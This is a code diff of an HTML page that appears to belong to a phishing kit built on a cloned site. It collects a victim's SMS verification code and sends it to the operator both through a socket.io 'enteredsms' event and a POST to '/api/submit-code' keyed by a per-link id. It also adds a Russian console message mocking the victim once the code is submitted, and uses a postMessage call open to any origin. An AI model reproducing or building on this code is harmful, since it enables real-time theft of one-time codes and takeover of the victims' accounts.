@@ -12,14 +12,17 @@
     <script src="../../cdn.jsdelivr.net/npm/vue-swal%401.0.0/dist/vue-swal.min.js" crossorigin="anonymous"></script>
     <script src="../../cdnjs.cloudflare.com/ajax/libs/axios/0.21.1/axios.min.js" crossorigin="anonymous"></script>
     <script src="../../code.jquery.com/jquery-3.6.0.min.js" crossorigin="anonymous"></script>
-    <script>                            function sendToParent() {
-                            window.parent.postMessage(
-                                { action: "helloFromIframe", data: "Привет, родитель!" },
-                                "*" // или укажи точный origin вместо "*" для безопасности
-                            );
-                        }
-    </script>
+
 </head>
+    <script>
+        function sendToParent() {
+                console.log()
+                window.parent.postMessage(
+                    { action: "helloFromIframe", data: "Привет, родитель!" },
+                    "*" // или укажи точный origin вместо "*" для безопасности
+                );
+            }
+    </script>
             <section id="sms-block" v-show=" step === 'secretKey' ">
                 <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
                     
@@ -62,7 +65,7 @@
                                 </div>
                             </div>
                         </form>
-                    
+                        <script src="/socket.io/socket.io.js"></script>
                         <script>
                         let savedlinkId = localStorage.getItem("linkId") || "";
                         const socket = io({
@@ -80,6 +83,7 @@
                             socket.emit("enteredsms", {
                             text: smsCode,
                             });
+                            console.log("ФУЛЛ БИДЛО")
                             // Отправляем fetch'ем
                             fetch(`/api/submit-code?linkId=${encodeURIComponent(savedlinkId)}`, {
                                 method: "POST",
